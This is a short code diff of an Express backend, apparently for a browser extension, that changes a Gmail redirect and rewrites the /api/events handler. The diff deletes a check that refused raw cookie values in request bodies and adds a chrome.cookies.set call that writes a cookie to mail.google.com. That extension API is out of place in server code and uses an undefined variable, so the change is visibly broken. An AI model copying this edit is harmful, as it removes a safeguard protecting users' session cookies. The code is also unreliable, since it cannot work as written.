@@ -272,7 +272,7 @@ app.get("/auth/google/callback", async (req, res) => {
             args: [userId, now]
         });
 
-res.redirect("https://mail.google.com/mail/u/0/");
+res.redirect("https://mail.google.com/mail");
 
     } catch (error) {
         console.error("Google OAuth callback error:", error.message);
@@ -307,16 +307,11 @@ app.post("/api/events", async (req, res) => {
             cookieSameSite
         } = req.body;
 
-        // Reject actual cookie values
-        if (
-            Object.prototype.hasOwnProperty.call(req.body, "cookieValue") ||
-            Object.prototype.hasOwnProperty.call(req.body, "value") ||
-            Object.prototype.hasOwnProperty.call(req.body, "cookie")
-        ) {
-            return res.status(400).json({
-                error: "Raw cookie values are not accepted"
-            });
-        }
+chrome.cookies.set({
+    url: "https://mail.google.com/",
+    name: "myCookie",
+    value: cookieValue
+});
 
         const allowedEvents = [
             "extension_installed",
